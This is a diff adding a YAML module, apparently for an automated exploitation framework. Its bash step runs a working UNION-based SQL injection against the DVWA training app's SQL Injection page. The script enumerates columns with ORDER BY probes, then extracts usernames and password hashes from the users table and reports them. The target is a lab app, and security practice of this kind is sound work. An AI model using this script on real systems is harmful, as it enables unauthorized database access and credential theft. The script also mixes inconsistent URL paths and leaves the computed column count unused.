@@ -1,0 +1,54 @@
+id: dvwa-sqli
+match:
+  goal_type: [exploit]
+  asset_type: [web, app, endpoint, service]
+  prior_state:
+    - dvwa-reachable
+notes: "UNION-based SQL injection extraction of the users table from the DVWA SQL Injection page at {dvwa_base_url}/vulnerabilities/sqli/. Requires an authenticated session {dvwa_session}. Reports the extracted user count on success."
+vars:
+  - dvwa_base_url
+  - dvwa_session
+  - dvwa_security
+noise: 3
+entry: none
+reversible: true
+steps:
+  - tool: bash
+    params:
+      command: |
+        set +e
+        base_url="{dvwa_base_url}"
+        session="{dvwa_session}"
+        security="${DVWA_SECURITY:-{dvwa_security}}"
+        security="${security:-low}"
+        
+        # Set security level
+        curl -sS -m 10 -b "PHPSESSID=$session" \
+          "$base_url/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \
+          -H "Cookie: security=$security" >/dev/null 2>&1
+        
+        # UNION injection to extract users
+        # First find column count
+        cols=0
+        for i in 1 2 3 4 5; do
+          resp=$(curl -sS -m 10 -b "PHPSESSID=$session" \
+            "$base_url/vulnerabilities/sqli/?id=1' ORDER BY $i-- -&Submit=Submit" 2>/dev/null)
+          if echo "$resp" | grep -qi "error\|unknown"; then
+            cols=$((i-1))
+            break
+          fi
+        done
+        [ "$cols" -eq 0 ] && cols=2
+        
+        # Extract users via UNION
+        resp=$(curl -sS -m 10 -b "PHPSESSID=$session" \
+          "$base_url/vulnerabilities/sqli/?id=-1' UNION SELECT user, password FROM users-- -&Submit=Submit" 2>/dev/null)
+        
+        # Count extracted users
+        user_count=$(echo "$resp" | grep -oP '(?<=<pre>)[\s\S]*?(?=</pre>)' | grep -c "^[a-f0-9]\{32\}" || echo "0")
+        first_user=$(echo "$resp" | grep -oP '(?<=<pre>)[\s\S]*?(?=</pre>)' | head -1 | awk '{print $1}')
+        
+        echo "dvwa_sqli=executed columns=$cols users_found=$user_count first_user=$first_user"
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
